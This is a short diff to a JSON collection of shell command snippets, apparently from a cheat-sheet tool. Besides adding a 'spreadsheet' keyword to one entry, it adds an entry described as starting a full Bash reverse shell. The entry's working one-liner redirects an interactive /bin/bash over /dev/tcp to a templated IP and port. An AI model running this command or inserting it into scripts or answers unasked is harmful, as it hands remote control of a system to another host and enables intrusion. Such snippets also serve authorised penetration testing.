@@ -1328,7 +1328,8 @@
       "array",
       "csv",
       "jq",
-      "bash"
+      "bash",
+      "spreadsheet"
     ]
   },
   {
@@ -2584,6 +2585,15 @@
       "rule",
       "dashes",
       "bash"
+    ]
+  },
+  {
+    "title": "bash",
+    "description": "Start a full Bash reverse shell over the built-in /dev/tcp client",
+    "command": "bash -c 'exec /bin/bash -i &>/dev/tcp/{{local_ip}}/{{port}} <&1'",
+    "keywords": [
+      "connect",
+      "back"
     ]
   }
 ]
